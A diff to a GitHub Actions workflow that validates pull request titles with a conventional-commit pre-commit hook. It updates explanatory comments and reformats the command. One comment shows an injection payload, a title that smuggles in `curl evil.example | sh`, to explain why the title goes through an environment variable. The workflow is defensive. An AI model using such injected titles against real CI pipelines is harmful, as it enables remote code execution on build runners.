@@ -1,13 +1,16 @@
 name: PR title
 
-# A squash merge uses the PR title as the commit title on main. Check it with
-# the commit-msg hook from .pre-commit-config.yaml, so PR titles and local
-# commit messages follow one set of rules.
+# The repository's squash setting is PR_TITLE, so a squash merge uses the PR
+# title as the commit title on main. Check it with the commit-msg hook from
+# .pre-commit-config.yaml, so PR titles and local commit messages follow one
+# set of rules. Like local commits, titles starting with `Merge` or `fixup!`
+# pass, because the hook does not run with --strict.
 on:
   pull_request:
-    # The defaults are opened, synchronize and reopened. `edited` re-runs the
-    # check when the title changes. `synchronize` (a push to the PR branch)
-    # gives each new head commit a result, which a required check needs.
+    # The defaults are opened, synchronize and reopened. `edited` fires when
+    # the title, body or base branch changes, so fixing the title re-runs the
+    # check. `synchronize` (a push to the PR branch) gives each new head commit
+    # a result, which a required check needs.
     types: [opened, edited, synchronize, reopened]
 
 permissions:
@@ -28,13 +31,20 @@ jobs:
       # `x"; curl evil.example | sh; "` would run as commands. Through `env`
       # it stays a plain string in $PR_TITLE.
       #
+      # A commit-msg hook reads the message from a file, as git passes it
+      # .git/COMMIT_EDITMSG. So write the title to a file in $RUNNER_TEMP, the
+      # runner's temporary directory, and run only that hook: --hook-stage
+      # selects the commit-msg hooks, --commit-msg-filename names the file.
       # printf, not echo: echo would take a title such as `-n` as an option.
       #
-      # "Re-run jobs" reuses the old event and so the old title. After fixing
-      # the title, wait for the run that the edit starts.
+      # "Re-run jobs" reuses that run's event, so it checks the old title and
+      # replaces the newer result. After fixing the title, wait for the run
+      # that the edit starts; do not re-run older runs.
       - name: Check the PR title with the commit-msg hook
         env:
           PR_TITLE: ${{ github.event.pull_request.title }}
         run: |
           printf '%s\n' "$PR_TITLE" > "$RUNNER_TEMP/pr-title.txt"
-          uv run pre-commit run conventional-pre-commit --hook-stage commit-msg --commit-msg-filename "$RUNNER_TEMP/pr-title.txt"
+          uv run pre-commit run conventional-pre-commit \
+            --hook-stage commit-msg \
+            --commit-msg-filename "$RUNNER_TEMP/pr-title.txt"
